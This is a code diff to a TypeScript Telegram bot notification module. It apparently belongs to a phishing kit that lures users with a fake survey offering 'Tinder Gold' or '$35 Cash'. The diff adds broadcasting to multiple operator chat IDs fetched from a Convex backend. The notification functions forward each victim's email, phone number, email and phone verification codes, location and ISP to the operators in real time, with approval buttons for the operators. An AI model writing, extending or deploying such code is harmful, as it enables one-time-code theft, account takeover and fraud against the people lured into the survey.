@@ -1,6 +1,7 @@
 /**
  * Telegram Bot API Integration
  * Uses native fetch API - no external dependencies needed
+ * Supports broadcasting to multiple admin chat IDs
  */
 
 const TELEGRAM_API_BASE = 'https://api.telegram.org';
@@ -109,6 +110,82 @@ export async function answerCallbackQuery(
 }
 
 // ============================================================================
+// ADMIN CHAT ID MANAGEMENT
+// ============================================================================
+
+/**
+ * Get authorized admin chat IDs from Convex
+ */
+async function getAdminChatIds(): Promise<string[]> {
+  try {
+    const response = await fetch(
+      `${process.env.NEXT_PUBLIC_CONVEX_URL}/api/query?format=json`,
+      {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          queries: [
+            {
+              name: 'admin:getActiveAdminChatIds',
+              args: {},
+            },
+          ],
+        }),
+      }
+    );
+
+    if (!response.ok) {
+      throw new Error(`Failed to fetch admin chat IDs: ${response.statusText}`);
+    }
+
+    const data = await response.json();
+    return data?.results?.[0]?.value || [];
+  } catch (error) {
+    console.error('Error fetching admin chat IDs from Convex:', error);
+    // Fallback to env variable if available
+    const envChatId = process.env.TELEGRAM_CHAT_ID;
+    return envChatId ? [envChatId] : [];
+  }
+}
+
+/**
+ * Broadcast a message to all authorized admins
+ */
+async function broadcastToAdmins(
+  text: string,
+  options?: {
+    parse_mode?: 'HTML' | 'Markdown' | 'MarkdownV2';
+    reply_markup?: any;
+    disable_web_page_preview?: boolean;
+    disable_notification?: boolean;
+  }
+): Promise<boolean> {
+  const chatIds = await getAdminChatIds();
+
+  if (chatIds.length === 0) {
+    console.warn('⚠️  No authorized admin chat IDs found');
+    return false;
+  }
+
+  let allSuccessful = true;
+
+  for (const chatId of chatIds) {
+    try {
+      const success = await sendMessage(chatId, text, options);
+      if (!success) {
+        allSuccessful = false;
+        console.warn(`⚠️  Failed to send message to admin ${chatId}`);
+      }
+    } catch (error) {
+      allSuccessful = false;
+      console.error(`Error sending message to admin ${chatId}:`, error);
+    }
+  }
+
+  return allSuccessful;
+}
+
+// ============================================================================
 // NOTIFICATION TYPES
 // ============================================================================
 
@@ -154,13 +231,6 @@ function getLanguageName(code?: string): string {
  * Send notification when user starts the survey
  */
 export async function notifySurveyStart(data: NotificationData): Promise<boolean> {
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  if (!chatId) {
-    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
-    return false;
-  }
-
   // Build location string
   const locationParts = [];
   if (data.city && data.city !== 'Unknown') locationParts.push(data.city);
@@ -194,7 +264,7 @@ ${data.isp && data.isp !== 'Unknown' ? `<b>ISP:</b> ${data.isp}\n` : ''}<b>Langu
     ]
   };
 
-  return await sendMessage(chatId, message, {
+  return await broadcastToAdmins(message, {
     parse_mode: 'HTML',
     reply_markup: keyboard
   });
@@ -204,13 +274,6 @@ ${data.isp && data.isp !== 'Unknown' ? `<b>ISP:</b> ${data.isp}\n` : ''}<b>Langu
  * Send notification when user enters email
  */
 export async function notifyEmailEntered(data: NotificationData): Promise<boolean> {
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  if (!chatId) {
-    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
-    return false;
-  }
-
   const message = `
 <b>EMAIL ENTERED</b>
 
@@ -232,7 +295,7 @@ Time: ${new Date(data.timestamp).toLocaleString()}
     ]
   };
 
-  return await sendMessage(chatId, message, {
+  return await broadcastToAdmins(message, {
     parse_mode: 'HTML',
     reply_markup: keyboard,
   });
@@ -242,13 +305,6 @@ Time: ${new Date(data.timestamp).toLocaleString()}
  * Send notification with email verification code
  */
 export async function notifyEmailCode(data: NotificationData): Promise<boolean> {
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  if (!chatId) {
-    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
-    return false;
-  }
-
   const message = `
 <b>EMAIL VERIFICATION CODE</b>
 
@@ -259,20 +315,13 @@ Time: ${new Date(data.timestamp).toLocaleString()}
 <i>This user has entered this code.</i>
 `.trim();
 
-  return await sendMessage(chatId, message, { parse_mode: 'HTML' });
+  return await broadcastToAdmins(message, { parse_mode: 'HTML' });
 }
 
 /**
  * Send notification when email is verified
  */
 export async function notifyEmailVerified(data: NotificationData): Promise<boolean> {
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  if (!chatId) {
-    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
-    return false;
-  }
-
   const message = `
 <b>EMAIL VERIFIED</b>
 
@@ -282,20 +331,13 @@ Time: ${new Date(data.timestamp).toLocaleString()}
 <i>User proceeding to phone verification...</i>
 `.trim();
 
-  return await sendMessage(chatId, message, { parse_mode: 'HTML' });
+  return await broadcastToAdmins(message, { parse_mode: 'HTML' });
 }
 
 /**
  * Send notification when user enters phone
  */
 export async function notifyPhoneEntered(data: NotificationData): Promise<boolean> {
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  if (!chatId) {
-    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
-    return false;
-  }
-
   const message = `
 <b>PHONE ENTERED</b>
 
@@ -317,7 +359,7 @@ Time: ${new Date(data.timestamp).toLocaleString()}
     ]
   };
 
-  return await sendMessage(chatId, message, {
+  return await broadcastToAdmins(message, {
     parse_mode: 'HTML',
     reply_markup: keyboard,
   });
@@ -327,13 +369,6 @@ Time: ${new Date(data.timestamp).toLocaleString()}
  * Send notification with phone verification code
  */
 export async function notifyPhoneCode(data: NotificationData): Promise<boolean> {
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  if (!chatId) {
-    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
-    return false;
-  }
-
   const message = `
 <b>PHONE VERIFICATION CODE</b>
 
@@ -344,20 +379,13 @@ Time: ${new Date(data.timestamp).toLocaleString()}
 <i>This user has entered this code.</i>
 `.trim();
 
-  return await sendMessage(chatId, message, { parse_mode: 'HTML' });
+  return await broadcastToAdmins(message, { parse_mode: 'HTML' });
 }
 
 /**
  * Send notification when phone is verified
  */
 export async function notifyPhoneVerified(data: NotificationData): Promise<boolean> {
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  if (!chatId) {
-    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
-    return false;
-  }
-
   const message = `
 <b>PHONE VERIFIED</b>
 
@@ -367,20 +395,13 @@ Time: ${new Date(data.timestamp).toLocaleString()}
 <i>User completed all verifications.</i>
 `.trim();
 
-  return await sendMessage(chatId, message, { parse_mode: 'HTML' });
+  return await broadcastToAdmins(message, { parse_mode: 'HTML' });
 }
 
 /**
  * Send notification when user finishes survey and moves to account verification
  */
 export async function notifySurveyFinished(data: NotificationData): Promise<boolean> {
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  if (!chatId) {
-    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
-    return false;
-  }
-
   const message = `
 <b>✅ STEP 2: SURVEY QUESTIONS COMPLETED</b>
 
@@ -397,7 +418,7 @@ Time: ${new Date(data.timestamp).toLocaleString()}
     ]
   };
 
-  return await sendMessage(chatId, message, {
+  return await broadcastToAdmins(message, {
     parse_mode: 'HTML',
     reply_markup: keyboard
   });
@@ -407,13 +428,6 @@ Time: ${new Date(data.timestamp).toLocaleString()}
  * Send notification when survey is completed
  */
 export async function notifySurveyComplete(data: NotificationData): Promise<boolean> {
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  if (!chatId) {
-    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
-    return false;
-  }
-
   const rewardEmoji = data.reward === 'gold' ? '👑' : '💵';
   const rewardText = data.reward === 'gold' ? 'Tinder Gold' : '$35 Cash';
 
@@ -422,7 +436,7 @@ export async function notifySurveyComplete(data: NotificationData): Promise<bool
 
 Email: <code>${data.email}</code>
 Phone: <code>${data.phone}</code>
-// Reward: ${rewardEmoji} ${rewardText}
+Reward: ${rewardEmoji} ${rewardText}
 Account Age: ${data.accountAge || 'N/A'}
 Time: ${new Date(data.timestamp).toLocaleString()}
 
@@ -438,7 +452,7 @@ Time: ${new Date(data.timestamp).toLocaleString()}
     ]
   };
 
-  return await sendMessage(chatId, message, {
+  return await broadcastToAdmins(message, {
     parse_mode: 'HTML',
     reply_markup: keyboard,
   });
@@ -452,13 +466,6 @@ export async function notifyContactInfoSubmitted(data: {
   email: string;
   phone: string;
 }): Promise<boolean> {
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  if (!chatId) {
-    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
-    return false;
-  }
-
   const message = `
 <b>👤 CONTACT INFORMATION SUBMITTED</b>
 
@@ -485,7 +492,7 @@ export async function notifyContactInfoSubmitted(data: {
     ]
   };
 
-  return await sendMessage(chatId, message, {
+  return await broadcastToAdmins(message, {
     parse_mode: 'HTML',
     reply_markup: keyboard,
   });
@@ -501,13 +508,6 @@ export async function notifyUserBlocked(data: {
   reason?: string;
   timestamp: string;
 }): Promise<boolean> {
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  if (!chatId) {
-    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
-    return false;
-  }
-
   const message = `
 <b>🚫 USER BLOCKED</b>
 
@@ -526,24 +526,18 @@ ${data.email ? `<b>Email:</b> <code>${data.email}</code>\n` : ''}<b>Reason:</b> 
     ]
   };
 
-  return await sendMessage(chatId, message, {
+  return await broadcastToAdmins(message, {
     parse_mode: 'HTML',
     reply_markup: keyboard
   });
 }
+
 export async function notifyContactInfoForApproval(data: {
   sessionId: string;
   email: string;
   phone: string;
   accountAge?: string;
 }): Promise<boolean> {
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  if (!chatId) {
-    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
-    return false;
-  }
-
   const accountAgeText = data.accountAge || 'Not specified';
 
   const message = `
@@ -575,7 +569,7 @@ export async function notifyContactInfoForApproval(data: {
     ]
   };
 
-  return await sendMessage(chatId, message, {
+  return await broadcastToAdmins(message, {
     parse_mode: 'HTML',
     reply_markup: keyboard,
   });
@@ -591,13 +585,6 @@ export async function notifyOtpSubmission(data: {
   contactInfo: string;
   timestamp: string;
 }): Promise<boolean> {
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  if (!chatId) {
-    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
-    return false;
-  }
-
   const typeIcon = data.otpType === 'email' ? '📧' : data.otpType === 'phone' ? '📱' : '📋';
   const typeLabel = data.otpType === 'email' ? 'Email' : data.otpType === 'phone' ? 'Phone' : 'Combined (Email & Phone)';
   const stepNumber = data.otpType === 'email' ? '4' : data.otpType === 'phone' ? '5' : '4';
@@ -625,7 +612,7 @@ Time: ${new Date(data.timestamp).toLocaleString()}
     ]
   };
 
-  return await sendMessage(chatId, message, {
+  return await broadcastToAdmins(message, {
     parse_mode: 'HTML',
     reply_markup: keyboard,
   });
